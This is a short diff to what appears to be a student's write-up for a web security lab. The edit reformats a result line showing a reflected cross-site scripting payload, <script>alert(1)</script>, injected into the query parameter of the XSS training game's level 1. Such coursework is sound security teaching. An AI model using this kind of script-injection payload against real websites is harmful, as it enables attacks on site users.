@@ -18,7 +18,7 @@ Mission Objective
 
 Results
 
-* https://xss-game.appspot.com/level1/frame?query=<script>alert(1)</script> 
+* `https://xss-game.appspot.com/level1/frame?query=<script>alert(1)</script>` 
 
 ![image](https://github.com/LPouliot/Soph-Spring-SEC-260-Web-Applications/assets/113251856/5bc811e2-7ff3-41e7-8bb7-56571f767c65)
 
